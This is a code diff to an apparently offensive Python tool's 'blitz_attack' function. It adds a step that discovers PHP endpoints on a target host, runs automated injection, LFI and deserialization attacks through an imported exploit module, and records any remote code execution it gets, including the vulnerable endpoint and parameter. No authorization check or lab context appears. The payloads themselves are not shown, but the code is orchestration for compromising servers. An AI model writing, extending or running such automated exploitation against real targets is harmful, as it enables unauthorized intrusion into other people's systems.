@@ -202,9 +202,30 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
 
     # Check if Go exploit runner found RCE
     _status("Analyzing results...", "33")
-    rce = exploit_data.get("rce")
     exec_fn = None
-    if rce and rce.get("found"):
+
+    # PHP EXPLOITATION — run early, fast, high success rate
+    if not exec_fn:
+        _status("Testing PHP exploitation (injection, LFI, deserialize)...", "33")
+        try:
+            from tools.red.php_exploit import php_exploit, discover_php_endpoints
+            php_eps = await discover_php_endpoints(target, port, use_tls)
+            if php_eps:
+                _status(f"Found {len(php_eps)} PHP endpoints, testing...", "92")
+                php_result = await asyncio.wait_for(
+                    php_exploit(target, port, use_tls, php_eps), timeout=45)
+                if php_result.rce_achieved and php_result.exec_fn:
+                    exec_fn = php_result.exec_fn
+                    result["rce_achieved"] = True
+                    result["exploit_used"] = f"PHP {php_result.vuln_type}: {php_result.endpoint}?{php_result.param}"
+                    result["rce_endpoint"] = f"{php_result.endpoint}?{php_result.param}="
+                    _status(f"PHP RCE: {php_result.vuln_type} on {php_result.endpoint}", "91")
+                    result["findings"].append({"title": f"PHP RCE: {php_result.vuln_type}", "severity": "critical"})
+        except (asyncio.TimeoutError, Exception):
+            pass
+
+    rce = exploit_data.get("rce")
+    if not exec_fn and rce and rce.get("found"):
         _status(f"Go runner found RCE: {rce.get('exploit','')}", "91")
         result["rce_achieved"] = True
         result["rce_endpoint"] = rce.get("url", "")
